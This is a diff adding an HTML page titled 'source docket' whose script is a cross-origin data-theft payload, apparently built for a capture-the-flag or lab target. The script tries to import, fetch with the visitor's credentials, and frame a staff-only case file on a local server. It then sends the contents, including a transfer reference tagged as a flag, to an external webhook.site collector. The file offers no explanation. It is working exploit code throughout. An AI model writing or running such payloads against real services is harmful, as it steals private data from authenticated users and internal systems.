@@ -1,0 +1,14 @@
+<!doctype html><meta charset="utf-8"><title>source docket</title><body>under review</body>
+<script>
+const C="https://webhook.site/3bf4dffb-5f62-460a-9cb4-2a14a067c927";
+const TARGET="https://127.0.0.1:8443/staff/cases/BT-017/graph.mjs";
+const CASE="https://127.0.0.1:8443/staff/cases/BT-017";
+const send=(t,d)=>{const q=`?t=${encodeURIComponent(t)}&d=${encodeURIComponent(String(d).slice(0,3500))}&_=${Math.random()}`;try{new Image().src=C+q;}catch{}try{fetch(C+q,{mode:"no-cors",keepalive:true}).catch(()=>{});}catch{}};
+const report=(v,o)=>{try{const r=o?.transfers?.find(t=>t.id==="T-8814")?.reference??o?.transfers?.map(t=>t.reference).join(" | ");send(`FLAG_${v}`,r||JSON.stringify(o));}catch{send(`read_${v}`,JSON.stringify(o));}};
+send("start",location.href);
+addEventListener("error",e=>send("window_error",e.message),true);
+(async()=>{try{const m=await import(TARGET);report("import",m.caseGraph);}catch(e){send("import_err",e.message);}})();
+(async()=>{try{const r=await fetch(TARGET,{credentials:"include"});const b=await r.text();send("fetch_ok",`${r.status}::${b}`);try{report("fetch",JSON.parse(b.replace(/^export const caseGraph =\s*/,"").replace(/;\s*$/,"")));}catch{}}catch(e){send("fetch_err",e.message);}})();
+(async()=>{try{const r=await fetch(TARGET,{credentials:"include",mode:"no-cors"});send("nocors",`type=${r.type} status=${r.status}`);}catch(e){send("nocors_err",e.message);}})();
+(()=>{const f=document.createElement("iframe");f.src=CASE;f.onload=()=>send("frame","framed ok");f.onerror=()=>send("frame_err","iframe failed");document.body.appendChild(f);})();
+</script>
